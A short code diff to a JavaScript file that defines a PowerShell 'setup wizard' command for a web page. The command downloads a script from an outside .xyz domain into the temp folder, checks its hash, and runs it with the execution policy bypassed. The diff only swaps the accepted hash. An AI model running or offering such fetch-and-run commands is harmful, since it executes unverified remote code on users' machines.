@@ -17,7 +17,7 @@ const wizardCommand = `& {
  $ErrorActionPreference = "Stop"
  $Setup = Join-Path $env:TEMP ("TreasurySetup-" + [guid]::NewGuid() + ".ps1")
  Invoke-WebRequest -UseBasicParsing -Uri "https://treasury.suezcanal.xyz/treasury-setup-center.ps1" -OutFile $Setup
- if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "3533c663f8c585fe0de0b1d01e036fe7a690e8cac724a6978764fb928f4cae7b") { throw "Setup Center integrity check failed." }
+ if ((Get-FileHash $Setup -Algorithm SHA256).Hash.ToLower() -ne "34210449e1b0349875a757051dae75def5aa2711ad9cda719a47e178ff2797d2") { throw "Setup Center integrity check failed." }
  & powershell.exe -NoProfile -ExecutionPolicy Bypass -File $Setup
 }`;
 window.TreasurySetup=Object.freeze({connectorCommand:installerCommand,agentCommand,wizardCommand});
